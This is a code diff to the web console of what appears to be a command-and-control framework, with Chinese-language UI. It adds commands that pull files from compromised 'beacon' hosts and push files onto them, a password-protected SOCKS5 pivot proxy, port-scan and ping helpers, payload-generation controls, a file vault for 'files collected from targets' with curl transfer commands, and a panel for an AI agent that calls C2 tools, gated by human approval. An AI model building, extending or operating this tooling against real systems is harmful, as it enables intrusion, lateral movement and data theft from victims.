+          <label title="升级协议后持续断联超过该时间，自动回退到升级前的协议">断联回退(s)<input type="number" step="1" min="5" value={opts.fallback_after_seconds} onChange={e => setOpts({ ...opts, fallback_after_seconds: e.target.value })} /></label>
         </div>
-        <button className="primary" disabled={!listenerId}>生成单阶段载荷</button>
+        <button className="primary" disabled={!listenerId}>{payloadType === 'registration' ? '生成注册载荷' : '生成一次性身份载荷'}</button>
       </form>
-      <div className="hint" style={{ padding: '12px 15px' }}>当前载荷：{generated ? generated.id : '尚未生成'}<br />载荷 Token：{generated ? generated.token : '—'}<br />历史：不保存</div>
     </Panel>
     <Panel title={generated ? generated.name : '投递方式'} eyebrow="DELIVERY">
       {!generated ? <div className="empty">生成载荷后在此显示投递方式。历史载荷不会出现在列表中。</div> : <div className="delivery">
@@ -882,6 +1085,15 @@ function commandArgs(cmdline, defaultPath) {
     args.task_id = rest[0] || ''
     return { cmd, args }
   }
+  if (cmd === 'download' || cmd === 'ldownload' || cmd === 'wdownload') {
+    args.path = rest[0] || ''
+    return { cmd, args }
+  }
+  if (cmd === 'upload' || cmd === 'lupload' || cmd === 'wupload') {
+    args.artifact_id = rest[0] || ''
+    args.path = rest[1] || ''
+    return { cmd, args }
+  }
   if (['cd', 'ls', 'cat', 'pwd', 'mkdir', 'rm', 'tail', 'tee', 'dd', 'df', 'free', 'sysinfo', 'ps', 'netstat', 'whoami', 'env'].includes(cmd)) {
     args.path = rest[0] || defaultPath
     if (cmd === 'tail') args.lines = Number(rest[1] || 20)
@@ -927,8 +1139,8 @@ const COMMAND_HELP = {
   'mkdir': { args: 'path', placeholder: '/tmp/newdir' },
   'rm': { args: 'path', placeholder: '/tmp/file' },
   'tail': { args: 'path lines', placeholder: '/var/log/syslog 50' },
-  'ping': { args: 'host [ports]', placeholder: '192.0.2.10 80,443,22' },
-  'nmap': { args: 'host [ports]', placeholder: '192.0.2.10 1-1024' },
+  'ping': { args: 'host [ports]', placeholder: '10.0.0.1 80,443,22' },
+  'nmap': { args: 'host [ports]', placeholder: '10.0.0.1 1-1024' },
   'luname': { args: '', placeholder: '' },
   'lps': { args: '', placeholder: '' },
   'lnetstat': { args: '', placeholder: '' },
@@ -937,7 +1149,7 @@ const COMMAND_HELP = {
   'tasks': { args: '', placeholder: '' },
   'killtask': { args: 'task_id', placeholder: 'task_xxxxxxxxx' },
   'settings': { args: '--min --max --current --jitter --finish --concurrency', placeholder: '--max 30 --min 5' },
-  'upgrade': { args: '--url|--host --port --protocol [--token] [--key]', placeholder: '--host 192.0.2.10 --port 9001 --protocol tcp' },
+  'upgrade': { args: '--url|--host --port --protocol [--token] [--key]', placeholder: '--host 10.0.0.5 --port 9001 --protocol tcp' },
   'fork': { args: '', placeholder: '' },
   'killbeacon': { args: '', placeholder: '' },
 }
@@ -1120,7 +1332,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
   const suggestions = pluginNames.filter(name => name.toLowerCase().startsWith(input.split(' ')[0].toLowerCase())).slice(0, 10)
 
   const localFetch = async (url, options = {}) => {
-    const res = await fetch(url, { ...options, headers: { 'X-PyExec-Auth': sessionStorage.getItem('pyexec_token') || '', ...(options.headers || {}) } })
+    const res = await fetch(url, { ...options, headers: { 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '', ...(options.headers || {}) } })
     return res.json()
   }
   const loadHistory = useCallback(async () => {
@@ -1470,17 +1682,35 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
     const entry = { id: entryId, cmd: cmdline, output: '正在创建任务…', status: '' }
     addOutput(entry); setInput(''); setShowSuggest(false)
     await recordHistory(cmdline, 'command')
+    if (cmd === 'download' || cmd === 'ldownload' || cmd === 'wdownload' || cmd === 'upload' || cmd === 'lupload' || cmd === 'wupload') {
+      setBusy(true)
+      try {
+        let result
+        if (cmd === 'download' || cmd === 'ldownload' || cmd === 'wdownload') {
+          if (!args.path) throw new Error('用法：download <目标文件路径>')
+          result = await action('file.collect', { beacon_id: beacon.id, path: args.path })
+          updateOutput(entry.id, `文件收集任务已创建：${result.task?.id || ''}\nTicket: ${result.ticket?.ticket_id || ''}\n文件会先保存到服务端文件管理。`)
+          if (result.task) void trackCommandTask(entry.id, result.task)
+        } else {
+          if (!args.artifact_id || !args.path) throw new Error('用法：upload <artifact_id> <目标路径>')
+          result = await action('file.push', { beacon_id: beacon.id, artifact_id: args.artifact_id, path: args.path })
+          updateOutput(entry.id, `文件下发任务已创建：${result.task?.id || ''}\nTicket: ${result.ticket?.ticket_id || ''}\n目标路径：${args.path}`)
+          if (result.task) void trackCommandTask(entry.id, result.task)
+        }
+      } catch (err) { updateOutput(entry.id, err.message); updateTaskStatus(entry.id, '下发失败') } finally { setBusy(false) }
+      return
+    }
     if (cmd === 'proxy' || cmd === 'socks') {
       setBusy(true)
       try {
         const tokens = parseCommandLine(cmdline).tokens
         const sub = String(tokens[1] || 'info').toLowerCase()
         let data
-        if (sub === 'start') data = await action('proxy.start', { beacon_id: beacon.id, port: Number(tokens[2] || 1080) })
+        if (sub === 'start') data = await action('proxy.start', { beacon_id: beacon.id, port: Number(tokens[2] || 1080), username: tokens[3] || '', password: tokens[4] || '' })
         else if (sub === 'stop') data = await action('proxy.stop', {})
         else data = await action('proxy.info', {})
         if (data?.status === 'approval_required') updateOutput(entry.id, `需要审批：${data.approval?.id || ''}`)
-        else if (sub === 'start') updateOutput(entry.id, `SOCKS5 已启动\n监听: 0.0.0.0:${data.port}\n用户名: ${data.username} 或目标 Beacon ID\n密码: ${data.password}\n活动会话: ${data.active_sessions || 0}`)
+        else if (sub === 'start') updateOutput(entry.id, `SOCKS5 已启动\n监听: 0.0.0.0:${data.port}\n用户名: ${data.username}（可用 ${data.username}:<BeaconID> 指定目标 Beacon）\n密码: ${data.password}\n活动会话: ${data.active_sessions || 0}`)
         else if (sub === 'stop') updateOutput(entry.id, `SOCKS5 已停止\n端口: ${data.port}`)
         else updateOutput(entry.id, JSON.stringify(data, null, 2))
       } catch (err) { updateOutput(entry.id, err.message) } finally { setBusy(false) }
@@ -1594,7 +1824,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
     ] },
     { id: 'network', label: '网络', items: [
       { label: '主机存活', command: 'ping', description: '对目标主机进行连通性探测。', params: [
-        { key: 'host', label: '目标主机 / IP', hint: '例如 192.0.2.10 或 example.com。', default: '127.0.0.1' },
+        { key: 'host', label: '目标主机 / IP', hint: '例如 192.168.1.1 或 example.com。', default: '127.0.0.1' },
       ], build: v => `ping ${shellQuote(v.host || '127.0.0.1')}` },
       { label: '端口扫描', command: 'nmap', description: '扫描目标主机的端口范围。', params: [
         { key: 'host', label: '目标主机 / IP', hint: '要扫描的主机名或 IP。', default: '127.0.0.1' },
@@ -1651,9 +1881,11 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       { label: '独立 Fork', command: 'fork', description: '派生一个参数完全相同的独立 Beacon 进程；两个进程互不依赖。', params: [] },
     ] },
     { id: 'proxy', label: '代理', items: [
-      { label: '启动 SOCKS5', command: 'proxy start', description: '在服务端启动按需 SOCKS5 网关。', params: [
+      { label: '启动 SOCKS5', command: 'proxy start', description: '在服务端启动按需 SOCKS5 网关，并设置强制用户名/密码认证。', params: [
         { key: 'proxyPort', label: 'SOCKS5 端口', hint: '服务端监听端口，默认 1080。', default: '1080', type: 'number' },
-      ], build: v => `proxy start ${Number(v.proxyPort || 1080)}` },
+        { key: 'proxyUser', label: '用户名', hint: '必须填写，默认 socks；可写成 socks:<BeaconID> 指定目标。', default: 'socks', type: 'text' },
+        { key: 'proxyPass', label: '密码', hint: '必须填写，连接代理时必须提供。', default: '', type: 'text' },
+      ], build: v => `proxy start ${Number(v.proxyPort || 1080)} ${shellQuote(v.proxyUser || '')} ${shellQuote(v.proxyPass || '')}` },
       { label: '代理状态', command: 'proxy info', description: '查看当前 SOCKS5 网关状态。', params: [] },
       { label: '停止代理', command: 'proxy stop', description: '停止 SOCKS5 网关。', params: [] },
     ] },
@@ -1690,6 +1922,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
         <div><span>Beacon ID</span><code>{beaconInfo.id}</code></div>
         <div><span>平台 / 协议</span><strong>{beaconInfo.platform} / {beaconInfo.protocol}</strong></div>
         <div><span>用户</span><strong>{beaconInfo.username || '—'}</strong></div>
+        <div><span>回连 IP</span><strong>{beaconInfo.remote_ip || beaconInfo.client_ip || '—'}</strong></div>
         <div><span>Python</span><strong>{beaconInfo.python_version || '—'}</strong></div>
         <div><span>当前目录</span><code>{beaconInfo.cwd || '—'}</code></div>
         <div><span>状态</span><strong><Status status={beaconInfo.status} /></strong></div>
@@ -1789,7 +2022,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
   }, [tab])
 
   return <div className="page beacon-page">
-    <header className="page-head"><div><button className="link" onClick={onBack}>← 返回</button><div className="eyebrow">BEACON WORKSPACE</div><h1>{beacon.hostname}<span>_</span></h1><p>{beacon.id} · {beacon.platform} · {beacon.protocol} · {beacon.username}</p></div><Status status={beacon.status} /></header>
+    <header className="page-head"><div><button className="link" onClick={onBack}>← 返回</button><div className="eyebrow">BEACON WORKSPACE</div><h1>{beacon.hostname}<span>_</span></h1><p>{beacon.id} · {beacon.platform} · {beacon.protocol} · {beacon.username} · 回连IP {beacon.remote_ip || beacon.client_ip || '—'}</p></div><Status status={beacon.status} /></header>
     {beaconInfo.status !== 'online' && <Banner text="Beacon 当前离线：任务不会立即执行。请等待心跳恢复后再下发，或重新生成载荷上线。" tone="error" />}
     <div className="workspace-tabs"><button className={tab === 'terminal' ? 'active' : ''} onClick={() => setTab('terminal')}>⌘ 命令界面</button><button className={tab === 'files' ? 'active' : ''} onClick={() => setTab('files')}>▤ 文件编辑界面</button><button className={tab === 'control' ? 'active' : ''} onClick={() => setTab('control')}>◈ Beacon 控制</button></div>
     {tab === 'terminal' ? <div className="command-workspace">
@@ -1933,14 +2166,14 @@ function Plugins({ plugins, refresh }) {
 }
 
 const AI_GUIDE_DEFAULT = {
-  SERVER_URL: 'http://127.0.0.1:18080', SERVER_SCHEME: 'http', SERVER_HOST: '127.0.0.1', SERVER_PORT: '18080',
-  LOCAL_WEB_URL: 'http://127.0.0.1:8765', PROJECT_DIR: '.', AI_CLIENT: 'clients/ai/client_ai.py',
+  SERVER_URL: 'http://127.0.0.1:61324', SERVER_SCHEME: 'http', SERVER_HOST: '127.0.0.1', SERVER_PORT: '61324',
+  LOCAL_WEB_URL: 'http://127.0.0.1:61323', PROJECT_DIR: '.', AI_CLIENT: 'clients/ai/client_ai.py',
   HUMAN_TOKEN: '<Human Token>', AI_WORKER_TOKEN: '<AI Worker Token>', AI_APPROVAL_TOKEN: '<AI Approval Token>',
 }
 
 const AI_GUIDE_CONTEXT_FIELDS = [
-  ['server_url', '服务端控制 API', 'http://127.0.0.1:18080'],
-  ['local_web_url', '本地 Web 客户端', 'http://127.0.0.1:8765'],
+  ['server_url', '服务端控制 API', 'http://127.0.0.1:61324'],
+  ['local_web_url', '本地 Web 客户端', 'http://127.0.0.1:61323'],
   ['project_dir', '项目目录', '客户端自动获取，获取不到时手填'],
   ['ai_client', 'AI 客户端路径', 'clients/ai/client_ai.py'],
   ['human_token', 'Human Token', '填写 Human Token'],
@@ -1968,7 +2201,7 @@ function AIGuide() {
   const [markdownMode, setMarkdownMode] = useState(true)
   const [saveMsg, setSaveMsg] = useState('')
   useEffect(() => {
-    fetch('/api/ai-guide-context', { headers: { 'X-PyExec-Auth': sessionStorage.getItem('pyexec_token') || '' } })
+    fetch('/api/ai-guide-context', { headers: { 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '' } })
       .then(r => { if (!r.ok) throw new Error(`HTTP ${r.status}`); return r.json() })
       .then(setContext)
       .catch(err => setLoadMsg(err.message))
@@ -2064,7 +2297,7 @@ function AIAgent({ onOpenApprovals }) {
   const [resetOpen, setResetOpen] = useState(false)
   const [resetBusy, setResetBusy] = useState(false)
   const [skillNotes, setSkillNotes] = useState([])
-  const authHeaders = () => ({ 'X-PyExec-Auth': sessionStorage.getItem('pyexec_token') || '' })
+  const authHeaders = () => ({ 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '' })
   const localJson = async (url, options = {}) => {
     const res = await fetch(url, { ...options, headers: { ...authHeaders(), ...(options.headers || {}) } })
     const data = await res.json().catch(() => ({}))
@@ -2394,7 +2627,7 @@ function AIAgent({ onOpenApprovals }) {
     <div className="ai-agent-layout">
       <Panel title="Agent 对话" eyebrow="TOOL-CALLING C2 AGENT" className="agent-chat-panel" right={<button className={chatMarkdown ? 'primary' : 'ghost'} onClick={() => setChatMarkdown(prev => !prev)}>{chatMarkdown ? 'Markdown 已开启' : 'Markdown 已关闭'}</button>}>
         <div className="agent-chat-log" ref={chatLogRef} onScroll={onChatScroll}>{messages.map((message, index) => <div key={index} className={`chat-msg ${message.role}`}><div className="chat-role">{message.role === 'user' ? 'OPERATOR' : 'AGENT'}</div>{message.thinking && <details className="chat-thinking" open><summary>思考过程</summary><pre>{message.thinking}</pre></details>}{chatMarkdown ? <div className="chat-content markdown"><ReactMarkdown remarkPlugins={[remarkGfm, remarkBreaks]} components={{ a: ({ node, ...props }) => <a {...props} target="_blank" rel="noreferrer" /> }}>{message.content}</ReactMarkdown></div> : <div className="chat-content">{message.content}</div>}{message.trace?.length > 0 && <details className="chat-trace"><summary>工具调用 {message.trace.length}</summary>{message.trace.map((trace, i) => <div key={i}><code>{trace.tool}</code><pre>{JSON.stringify(trace.args, null, 2)}{'\n→\n'}{JSON.stringify(trace.result, null, 2).slice(0, 2000)}</pre></div>)}</details>}</div>)}{busy && <div className="chat-msg assistant live"><div className="chat-role">AGENT · LIVE</div><div className="chat-content">{liveStatus || 'AI 正在思考并调用工具…'}</div></div>}</div>
-        {serverApprovalWait && <div className="agent-server-approval-banner"><span className="approval-wait-dot" /><div><strong>AI 已暂停，等待人工审批</strong><small>{serverApprovalWait.action || '工具调用'} · {serverApprovalWait.id || ''}</small></div><button className="primary" onClick={() => onOpenApprovals?.()}>前往审批</button></div>}
+        {serverApprovalWait && <div className="agent-server-approval-banner"><span className="approval-wait-dot" /><div><strong>AI 已暂停，等待人工审批</strong><small title={serverApprovalWait.note || ''}>{serverApprovalWait.action || '工具调用'} · {serverApprovalWait.note || '未提供备注'} · {serverApprovalWait.id || ''}</small></div><button className="primary" onClick={() => onOpenApprovals?.()}>前往审批</button></div>}
         {error && <div className="banner error">{error}</div>}
         <div className="agent-chat-input"><textarea value={input} onChange={e => setInput(e.target.value)} onKeyDown={e => { if (e.key === 'Enter' && !e.shiftKey) { e.preventDefault(); send() } }} placeholder="发送消息。AI 正在执行时会自动排队；Shift+Enter 换行。" /><button className="primary" onClick={send}>发送</button><button className="ghost danger" onClick={() => stopAgent(true)} disabled={!busy}>急停</button></div>
       </Panel>
@@ -2441,7 +2674,7 @@ function Notebooks() {
   const [message, setMessage] = useState('')
   const [busy, setBusy] = useState(false)
   const [deleteArmed, setDeleteArmed] = useState(false)
-  const auth = () => ({ 'X-PyExec-Auth': sessionStorage.getItem('pyexec_token') || '' })
+  const auth = () => ({ 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '' })
   const request = async (url, options = {}) => {
     const res = await fetch(url, { ...options, headers: { ...auth(), ...(options.headers || {}) } })
     const data = await res.json().catch(() => ({}))
@@ -2519,6 +2752,235 @@ function Notebooks() {
   </div>
 }
 
+function FileManagerPage({ beacons }) {
+  const [files, setFiles] = useState([])
+  const [tickets, setTickets] = useState([])
+  const [settings, setSettings] = useState({ ip_allowlist: ['0.0.0.0/0'], allow_browser_upload: true, payload_download_ip_restricted: true })
+  const [ipDraft, setIpDraft] = useState('')
+  const [importOpen, setImportOpen] = useState(false)
+  const [importText, setImportText] = useState('')
+  const [msg, setMsg] = useState('')
+  const [busy, setBusy] = useState(false)
+  const [pushArtifact, setPushArtifact] = useState(null)
+  const [pushBeacon, setPushBeacon] = useState('')
+  const [pushPath, setPushPath] = useState('')
+  const [ticketModal, setTicketModal] = useState(null)
+  const [ticketIpDraft, setTicketIpDraft] = useState('')
+  const [ticketImportOpen, setTicketImportOpen] = useState(false)
+  const [ticketImportText, setTicketImportText] = useState('')
+  const emptyTicketForm = { direction: 'upload', artifact_id: '', folder: '', filename: '', max_bytes: 2147483648, max_uses: 1, unlimited_uses: false, ttl_seconds: 3600, unlimited_ttl: false, allowed_ips: [] }
+  const [ticketForm, setTicketForm] = useState(emptyTicketForm)
+  const auth = () => ({ 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '' })
+  const onlineBeacons = beacons.filter(item => item.status === 'online')
+  const load = useCallback(async () => {
+    try {
+      const [f, t, s] = await Promise.all([action('file.artifact.list'), action('file.ticket.list'), action('file.settings.get')])
+      setFiles(f || []); setTickets(t || []); setSettings(s || {})
+    } catch (err) { setMsg(err.message) }
+  }, [])
+  useEffect(() => { load() }, [load])
+  const uploadBrowser = async (file) => {
+    if (!file) return
+    setBusy(true); setMsg(`上传 ${file.name} …`)
+    try {
+      const response = await fetch('/api/file-manager/upload', { method: 'POST', headers: { ...auth(), 'X-File-Name': encodeURIComponent(file.name) }, body: file })
+      if (!response.ok) throw new Error(`上传失败：HTTP ${response.status}`)
+      const data = await response.json()
+      setMsg(`已上传到服务端：${data.name || file.name} · ${data.size || file.size} B`)
+      await load()
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const downloadBrowser = async (artifact) => {
+    setBusy(true); setMsg(`下载 ${artifact.name} 到浏览器…`)
+    try {
+      const response = await fetch(`/api/file-manager/files/${encodeURIComponent(artifact.artifact_id)}/download`, { headers: auth() })
+      if (!response.ok) throw new Error(`下载失败：HTTP ${response.status}`)
+      const blob = await response.blob()
+      const url = URL.createObjectURL(blob)
+      const link = document.createElement('a')
+      link.href = url; link.download = artifact.name || 'download.bin'; link.click()
+      URL.revokeObjectURL(url)
+      setMsg(`已下载到浏览器：${artifact.name}`)
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const deleteFile = async (artifact) => {
+    if (!window.confirm(`删除 ${artifact.name}？`)) return
+    setBusy(true); setMsg('')
+    try { await action('file.artifact.delete', { artifact_id: artifact.artifact_id }); setMsg(`已删除 ${artifact.name}`); await load() }
+    catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const openPush = (artifact) => { setPushArtifact(artifact); setPushBeacon(onlineBeacons[0]?.id || ''); setPushPath(`/tmp/${artifact.name || 'file.bin'}`) }
+  const pushToBeacon = async () => {
+    if (!pushArtifact || !pushBeacon || !pushPath.trim()) { setMsg('请选择 Beacon 并填写目标路径'); return }
+    setBusy(true); setMsg('')
+    try {
+      const result = await action('file.push', { beacon_id: pushBeacon, artifact_id: pushArtifact.artifact_id, path: pushPath.trim() })
+      setMsg(`已下发文件任务：${result.task?.id || ''}`)
+      setPushArtifact(null)
+      await load()
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const addIp = () => {
+    const value = ipDraft.trim()
+    if (!value) return
+    setSettings(prev => ({ ...prev, ip_allowlist: [...new Set([...(prev.ip_allowlist || []), value])] }))
+    setIpDraft('')
+  }
+  const removeIp = (value) => setSettings(prev => ({ ...prev, ip_allowlist: (prev.ip_allowlist || []).filter(item => item !== value) }))
+  const importIps = () => {
+    const values = importText.split(/[\n,]+/).map(item => item.trim()).filter(Boolean)
+    if (values.length) setSettings(prev => ({ ...prev, ip_allowlist: [...new Set([...(prev.ip_allowlist || []), ...values])] }))
+    setImportText(''); setImportOpen(false)
+  }
+  const openCreateTicket = () => {
+    setTicketForm({ ...emptyTicketForm, allowed_ips: [...(settings.ip_allowlist || [])] })
+    setTicketIpDraft('')
+    setTicketImportOpen(false); setTicketImportText('')
+    setTicketModal({ mode: 'create' })
+  }
+  const openEditTicket = (ticket) => {
+    setTicketForm({
+      direction: ticket.direction, artifact_id: '', folder: ticket.folder || '', filename: ticket.filename || '',
+      max_bytes: ticket.max_bytes || 2147483648,
+      max_uses: Number(ticket.max_uses ?? 1) || 1,
+      unlimited_uses: Number(ticket.max_uses ?? 1) === 0,
+      ttl_seconds: Number(ticket.expires_at || 0) > 0 ? Math.max(30, Math.round((Number(ticket.expires_at || 0) - Date.now() / 1000))) : 3600,
+      unlimited_ttl: Number(ticket.expires_at || 0) === 0,
+      allowed_ips: ticket.allowed_ips || [],
+    })
+    setTicketIpDraft('')
+    setTicketImportOpen(false); setTicketImportText('')
+    setTicketModal({ mode: 'edit', ticket_id: ticket.id })
+  }
+  const addTicketIp = () => {
+    const value = ticketIpDraft.trim()
+    if (!value) return
+    setTicketForm(prev => ({ ...prev, allowed_ips: [...new Set([...(prev.allowed_ips || []), value])] }))
+    setTicketIpDraft('')
+  }
+  const removeTicketIp = (value) => setTicketForm(prev => ({ ...prev, allowed_ips: (prev.allowed_ips || []).filter(item => item !== value) }))
+  const importTicketIps = () => {
+    const values = ticketImportText.split(/[\n,]+/).map(item => item.trim()).filter(Boolean)
+    if (values.length) setTicketForm(prev => ({ ...prev, allowed_ips: [...new Set([...(prev.allowed_ips || []), ...values])] }))
+    setTicketImportText(''); setTicketImportOpen(false)
+  }
+  const saveTicket = async () => {
+    if (!ticketForm.allowed_ips.length) { setMsg('请至少为这个 Ticket 添加一个允许来源 IP'); return }
+    setBusy(true); setMsg('')
+    try {
+      const payload = { direction: ticketForm.direction, artifact_id: ticketForm.artifact_id, folder: ticketForm.folder, filename: ticketForm.filename, max_bytes: Number(ticketForm.max_bytes), max_uses: ticketForm.unlimited_uses ? 0 : Number(ticketForm.max_uses || 1), ttl_seconds: ticketForm.unlimited_ttl ? 0 : Number(ticketForm.ttl_seconds || 0), allowed_ips: ticketForm.allowed_ips }
+      if (ticketModal?.mode === 'edit') {
+        await action('file.ticket.update', { ticket_id: ticketModal.ticket_id, ...payload })
+        setMsg('Ticket 已更新')
+      } else {
+        const created = await action('file.ticket.create', payload)
+        setMsg(`Ticket 已创建：${created.url || created.url_path || created.ticket_id}`)
+      }
+      setTicketModal(null); await load()
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const deleteTicket = async (ticket) => {
+    if (!window.confirm(`删除 Ticket ${ticket.id}？`)) return
+    try { await action('file.ticket.delete', { ticket_id: ticket.id }); setMsg(`Ticket 已删除：${ticket.id}`); await load() }
+    catch (err) { setMsg(err.message) }
+  }
+  const deleteInvalidTickets = async () => {
+    if (!window.confirm('移除所有失效传输路径？')) return
+    setBusy(true); setMsg('')
+    try {
+      const result = await action('file.ticket.delete_invalid', {})
+      setMsg(`已移除 ${result.count || 0} 条失效传输路径`)
+      await load()
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const ticketCurl = (ticket) => {
+    const base = ticket.url || `${window.location.protocol}//${window.location.hostname}:61325${ticket.url_path || ''}`
+    if (ticket.direction === 'upload') return `curl -fS -X PUT -H "X-File-Name: <原文件名>" --data-binary @<本地文件> "${base}"`
+    return `curl -fL -o "<保存文件名>" "${base}<随机文件夹>/<原文件名>.file"`
+  }
+  const copyTicketCurl = async (ticket) => {
+    try { await navigator.clipboard.writeText(ticketCurl(ticket)); setMsg('curl 命令已复制') }
+    catch { setMsg(ticketCurl(ticket)) }
+  }
+  const saveSettings = async () => {
+    setBusy(true); setMsg('')
+    try {
+      const saved = await action('file.settings.set', {
+        ip_allowlist: settings.ip_allowlist || [],
+        allow_browser_upload: !!settings.allow_browser_upload,
+        payload_download_ip_restricted: !!settings.payload_download_ip_restricted,
+      })
+      setSettings(saved); setMsg('文件管理设置已保存')
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+
+  const ticketDisplayState = (ticket) => {
+    const maxUses = Number(ticket.max_uses ?? 1)
+    const usedCount = Number(ticket.used_count ?? (ticket.used ? 1 : 0))
+    if (ticket.invalid || (maxUses > 0 && usedCount >= maxUses)) return 'invalid'
+    if (usedCount > 0) return 'used'
+    return 'success'
+  }
+  const ticketStatusText = (ticket) => {
+    const state = ticketDisplayState(ticket)
+    if (state === 'invalid') return '失效'
+    if (state === 'success') return '成功'
+    const maxUses = Number(ticket.max_uses ?? 1)
+    return `已使用 ${Number(ticket.used_count ?? 0)}/${maxUses === 0 ? '∞' : maxUses}`
+  }
+  const ticketStatusClass = (ticket) => {
+    const state = ticketDisplayState(ticket)
+    return state === 'invalid' ? 'failed' : state === 'success' ? 'succeeded' : 'waiting'
+  }
+  const fmtBytes = (value) => {
+    const n = Number(value || 0)
+    if (n >= 1024 ** 3) return `${(n / 1024 ** 3).toFixed(2)} GB`
+    if (n >= 1024 ** 2) return `${(n / 1024 ** 2).toFixed(2)} MB`
+    if (n >= 1024) return `${(n / 1024).toFixed(1)} KB`
+    return `${n} B`
+  }
+  return <div className="page file-manager-page">
+    <header className="page-head"><div><div className="eyebrow">ARTIFACT VAULT / 61325 TRANSFER PLANE</div><h1>文件管理<span>_</span></h1><p>管理从目标收集的文件、下发到目标的服务端文件，以及 61325 随机传输路径和来源 IP 白名单。</p></div><div className="quick-buttons"><label className="ghost file-upload-label">{busy ? '处理中…' : '上传文件到服务端'}<input type="file" onChange={e => { const file = e.target.files?.[0]; e.target.value = ''; uploadBrowser(file) }} disabled={busy} /></label><button className="ghost" onClick={load}>刷新</button></div></header>
+    {msg && <Banner text={msg} />}
+    <Panel title="服务端文件" eyebrow="SERVER ARTIFACTS" right={<span className="micro">{files.length} FILES · MAX 10 VISIBLE</span>}>
+      <div className="file-table-scroll">
+        <div className="table file-table">
+          <div className="tr th"><span>文件名</span><span>来源</span><span>大小</span><span>状态</span><span>操作</span></div>
+          {files.map(file => <div className="tr" key={file.artifact_id}><span><strong className="mono file-storage-path" title={`/${file.storage_folder || '—'}/${file.storage_filename || file.name}`}>/{file.storage_folder || '—'}/{file.storage_filename || file.name}</strong></span><span className="mono">{file.beacon_id || file.source || 'browser'}<br />{file.source_ip || '—'}</span><span className="mono">{fmtBytes(file.size)}</span><span><Status status={file.status === 'ready' ? 'succeeded' : 'waiting'} /></span><span className="quick-buttons"><button className="link" onClick={() => downloadBrowser(file)}>下载到浏览器</button><button className="link" onClick={() => openPush(file)}>下发到 Beacon</button><button className="link danger" onClick={() => deleteFile(file)}>删除</button></span></div>)}
+          {!files.length && <div className="empty">文件管理中还没有文件。可以在目标终端执行 download &lt;路径&gt;，或从本页上传。</div>}
+        </div>
+      </div>
+    </Panel>
+    <div className="file-section-gap" />
+    <Panel title="传输路径 Ticket" eyebrow="RANDOM PATHS / 61325" right={<div className="quick-buttons ticket-head-actions"><span className="micro ticket-count">{tickets.length} TICKETS</span><button className="ghost" onClick={openCreateTicket}>＋ 新增 Ticket</button><button className="ghost danger" onClick={deleteInvalidTickets} disabled={busy}>一键移除失效传输路径</button></div>}>
+      <div className="hint file-ticket-hint">Ticket 是 61325 文件传输的随机临时路径。它绑定传输方向、文件、Beacon、来源 IP、有效期和大小限制，目标只能按对应随机路径上传或下载文件。错误或过期路径统一返回 401 / 0 字节。</div>
+      <div className="table file-table ticket-table">
+        <div className="tr th"><span>ID</span><span>方向</span><span>上传 / 下载命令</span><span>白名单</span><span>状态</span><span>操作</span></div>
+        {tickets.map(ticket => <div className="tr" key={ticket.id}><span className="mono">{ticket.id}</span><span>{ticket.direction === 'upload' ? '上传' : '下载'}</span><span className="mono ticket-url-cell"><em>{ticket.direction === 'upload' ? '上传命令' : '下载命令'}</em><code className="ticket-curl" title={ticketCurl(ticket)}>{ticketCurl(ticket)}</code></span><span className="mono">{(ticket.allowed_ips || []).join(', ') || '—'}</span><span><span className={`status ${ticketStatusClass(ticket)}`}>{ticketStatusText(ticket)}</span></span><span className="quick-buttons"><button className="link" onClick={() => openEditTicket(ticket)}>编辑</button><button className="link danger" onClick={() => deleteTicket(ticket)}>删除</button><button className="link" onClick={() => copyTicketCurl(ticket)}>复制命令</button></span></div>)}
+        {!tickets.length && <div className="empty">还没有文件传输 Ticket。</div>}
+      </div>
+    </Panel>
+    <div className="file-section-gap" />
+    <Panel title="传输安全设置" eyebrow="61325 ACCESS CONTROL">
+      <div className="file-security-panel">
+        <div className="file-security-section">
+          <div className="file-security-head"><div><strong>来源 IP 白名单</strong><small>默认作用于 61325 的 /f 和 /u 文件传输路径；是否作用于 /p 载荷下载由下方开关决定</small></div><button className="ghost" onClick={() => setImportOpen(true)}>批量导入</button></div>
+          <div className="ip-pill-list">{settings.ip_allowlist?.length ? settings.ip_allowlist.map((value, index) => <span className="ip-pill" key={`${value}-${index}`}><code>{value}</code><button onClick={() => removeIp(value)} aria-label={`删除 ${value}`}>×</button></span>) : <span className="empty">尚未设置白名单；Ticket 将绑定发起 Beacon 的来源 IP。</span>}</div>
+          <div className="ip-add-row"><input value={ipDraft} onChange={e => setIpDraft(e.target.value)} onKeyDown={e => { if (e.key === 'Enter') { e.preventDefault(); addIp() } }} placeholder="CIDR / IP，例如 192.0.2.0/24" /><button className="primary" onClick={addIp}>添加 IP</button></div><div className="hint">0.0.0.0/0 表示允许所有 IPv4。默认勾选载荷下载限制时，/p 也会使用这份白名单。</div>
+        </div>
+        <div className="file-limit-grid">
+          <label className="checkbox-line"><input type="checkbox" checked={!!settings.allow_browser_upload} onChange={e => setSettings({ ...settings, allow_browser_upload: e.target.checked })} /> 允许浏览器上传到服务端</label>
+          <label className="checkbox-line"><input type="checkbox" checked={!!settings.payload_download_ip_restricted} onChange={e => setSettings({ ...settings, payload_download_ip_restricted: e.target.checked })} /> 载荷下载也受 IP 白名单限制（勾选后 /p 也检查，白名单为空时全部拒绝）</label>
+          <button className="primary" onClick={saveSettings} disabled={busy}>保存设置</button>
+        </div>
+      </div>
+    </Panel>
